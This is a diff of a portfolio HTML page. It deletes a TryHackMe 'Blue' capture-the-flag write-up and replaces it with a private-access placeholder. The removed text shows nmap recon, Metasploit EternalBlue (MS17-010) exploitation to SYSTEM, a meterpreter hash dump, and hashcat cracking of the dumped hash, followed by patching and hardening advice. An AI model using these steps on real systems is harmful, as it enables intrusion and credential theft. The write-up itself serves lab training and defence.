@@ -1,140 +1,18 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Blue — TryHackMe Writeup (Lanky)</title>
-  <meta name="description" content="TryHackMe: Blue — EternalBlue (MS17-010) on Windows 7 to SYSTEM.">
-  <link rel="stylesheet" href="../assets/style.css?v=10">
-  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'><text y='14' font-size='14'>&#127875;</text></svg>">
+  <meta name="robots" content="noindex,nofollow,noarchive">
+  <title>Blue — Private write-up</title>
+  <link rel="stylesheet" href="../assets/style.css?v=11">
 </head>
 <body>
-  <header class="nav">
-    <div class="wrap">
-      <a class="brand" href="../index.html">lanky<span class="accent">.pwns</span></a>
-      <a class="link" href="../index.html#lab">← all writeups</a>
-    </div>
-  </header>
-
-  <article class="wrap">
-    <a class="back" href="../index.html#lab">back to writeups</a>
-    <img class="wu-logo" src="../assets/logos/thm-blue.png" alt="Blue logo">
-    <h1 style="margin-top:16px;">Blue</h1>
-    <div class="subtitle">TryHackMe · <a href="https://tryhackme.com/room/blue" target="_blank" rel="noopener">tryhackme.com/room/blue</a></div>
-    <div class="machine-meta">
-      <span class="pill" style="color:var(--cyan);border-color:rgba(46,230,214,0.35)">Windows</span>
-      <span class="pill diff-easy">Easy</span>
-      <span class="pill">EternalBlue</span>
-      <span class="pill rooted">● Completed</span>
-    </div>
-
-    <div class="contact" style="margin:0 0 22px;">
-      <a class="btn primary" href="https://www.youtube.com/watch?v=4cbWAqjNt_M" target="_blank" rel="noopener">▶ Watch the walkthrough</a>
-    </div>
-
-    <div class="callout">
-      <span class="tag">TL;DR</span>
-      Unpatched Windows 7 vulnerable to <strong>MS17-010 (EternalBlue)</strong>. Exploit over SMB for a
-      SYSTEM shell, then dump and crack a local account's NTLM hash.
-    </div>
-
-    <h2><span class="num">01</span>Recon</h2>
-    <pre data-lang="bash"><code>nmap -sC -sV -oN nmap/blue 10.10.X.X
-# 135 msrpc, 139/445 SMB, 3389 RDP — Windows 7 Pro
-# SMB vuln scan:
-nmap -p445 --script smb-vuln-ms17-010 10.10.X.X   # VULNERABLE: MS17-010</code></pre>
-
-    <h2><span class="num">02</span>Exploitation — EternalBlue</h2>
-    <pre data-lang="bash"><code>msfconsole -q
-use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS 10.10.X.X
-set LHOST tun0
-run
-# -> shell as NT AUTHORITY\SYSTEM</code></pre>
-    <p>Backgrounded the shell and upgraded to a full meterpreter, then migrated into a stable x64 process so the session survived.</p>
-
-    <h2><span class="num">03</span>Post-exploitation — dump &amp; crack</h2>
-    <pre data-lang="bash"><code>meterpreter &gt; hashdump
-# Administrator:500:...   Jon:1000:aad3b...:ffb43f0de35be4d9917ac0cc8ad57f8d:::
-# crack the non-default user (Jon):
-hashcat -m 1000 jon.hash /usr/share/wordlists/rockyou.txt   # -> alqfna22</code></pre>
-    <div class="flag"><span class="label">flags (×3)</span>THM{…} — root of C:\, SAM/config, and Jon's Documents</div>
-
-    <h2><span class="num">04</span>Takeaways</h2>
-    <ul>
-      <li><strong>Patch management is the whole lesson</strong> — MS17-010 was fixed in 2017; unpatched SMB is instant SYSTEM.</li>
-      <li><strong>Disable SMBv1</strong> and segment/​firewall 445 off untrusted networks.</li>
-      <li>Local NTLM hashes crack fast against rockyou when passwords are weak — enforce length + block reuse.</li>
-    </ul>
-
-
-
-    <aside class="writeup-evidence" aria-label="Professional capability evidence">
-      <span class="tag">ACS / SFIA technical evidence</span>
-      <p>This authorised lab documents a complete technical solution path: scoping, enumeration, hypothesis testing, exploitation, validation and remediation analysis. It demonstrates technical breadth and written communication; professional responsibility level is evidenced separately through employment episodes and referees.</p>
-      <div class="chips"><span class="chip">VUAS · Vulnerability assessment</span><span class="chip">PENT · Penetration testing</span><span class="chip">SCTY · Information security</span><span class="chip">IAMT · Identity &amp; access</span></div>
-    </aside>
-    <section class="hardening-guides" id="hardening-guides">
-      <h2><span class="num">◆</span>If this were my environment</h2>
-      <p>This was a direct consequence of an unsupported, unpatched operating system exposing SMBv1. I would remove the legacy protocol and make missing critical updates a deployment-blocking condition.</p>
-      <div class="hardening-plan">
-        <span class="tag">Priority controls</span>
-        <ul>
-        <li>Retire Windows 7, apply MS17-010 everywhere it still exists during migration, and verify remediation with authenticated scanning.</li>
-        <li>Disable SMBv1, require modern SMB dialects and signing, and allow TCP/445 only between systems with a documented need.</li>
-        <li>Use Windows LAPS and long unique local passwords so a dumped local hash cannot be reused across the fleet.</li>
-        <li>Track CISA KEV and vendor advisories in a risk-based patch process with deadlines, ownership and exception review.</li>
-        </ul>
-      </div>
-
-      <h3>Hardening guides and benchmarks</h3>
-      <p class="guide-intro">These references offer different implementation paths: consensus benchmarks, prescriptive government checklists, vendor baselines and application-security verification requirements. I would select the profile that matches the system's role, document exceptions, test it in staging and continuously measure drift.</p>
-      <div class="guide-grid">
-        <a class="guide-card" href="https://learn.microsoft.com/en-us/security-updates/securitybulletins/2017/ms17-010" target="_blank" rel="noopener">
-          <span class="guide-source">Microsoft</span>
-          <strong>MS17-010 security bulletin</strong>
-          <span>Official remediation details for the SMBv1 flaws used by EternalBlue.</span>
-        </a>
-        <a class="guide-card" href="https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-security-hardening" target="_blank" rel="noopener">
-          <span class="guide-source">Microsoft</span>
-          <strong>SMB security hardening</strong>
-          <span>Signing, encryption, guest access, dialect controls and defenses against credential relay.</span>
-        </a>
-        <a class="guide-card" href="https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview" target="_blank" rel="noopener">
-          <span class="guide-source">Microsoft</span>
-          <strong>Windows LAPS</strong>
-          <span>Automatic rotation and protected storage of unique local administrator passwords.</span>
-        </a>
-        <a class="guide-card" href="https://learn.microsoft.com/en-us/windows/security/operating-system-security/device-management/windows-security-configuration-framework/windows-security-baselines" target="_blank" rel="noopener">
-          <span class="guide-source">Microsoft</span>
-          <strong>Windows security baselines</strong>
-          <span>Microsoft-recommended Group Policy and MDM settings for Windows clients and servers.</span>
-        </a>
-        <a class="guide-card" href="https://www.cisecurity.org/cis-benchmarks" target="_blank" rel="noopener">
-          <span class="guide-source">CIS</span>
-          <strong>CIS Benchmarks</strong>
-          <span>Consensus configuration baselines for operating systems, servers, containers and applications.</span>
-        </a>
-        <a class="guide-card" href="https://public.cyber.mil/stigs/downloads/" target="_blank" rel="noopener">
-          <span class="guide-source">DISA</span>
-          <strong>STIG Document Library</strong>
-          <span>DoD hardening checklists for Windows, Linux, Active Directory, IIS, databases and application servers.</span>
-        </a>
-        <a class="guide-card" href="https://www.cisecurity.org/controls/v8" target="_blank" rel="noopener">
-          <span class="guide-source">CIS</span>
-          <strong>CIS Critical Security Controls v8</strong>
-          <span>A prioritized control program for inventory, access, vulnerability management, logging and recovery.</span>
-        </a>
-      </div>
-      <div class="callout hardening-note">
-        <span class="tag">Operational note</span>
-        CIS and DISA profiles can affect compatibility. Apply them through version-controlled policy, start in audit mode where supported, test business workloads and record every exception with an owner and review date.
-      </div>
-    </section>
-
-    <p style="margin-top:40px;"><a class="back" href="../index.html#lab">back to writeups</a></p>
-  </article>
-
-  <footer><div class="wrap">Blue · TryHackMe · Lanky &nbsp;·&nbsp; <a href="../index.html#lab">all writeups</a></div></footer>
+  <main class="wrap">
+    <p><a href="../index.html#lab">← Back to Hacking Lab</a></p>
+    <h1>Blue</h1>
+    <p>This write-up is unavailable on the public portfolio.</p>
+    <p><a href="https://lankyonline.org/lab.html">Sign in to the private Hacking Lab</a></p>
+  </main>
 </body>
 </html>
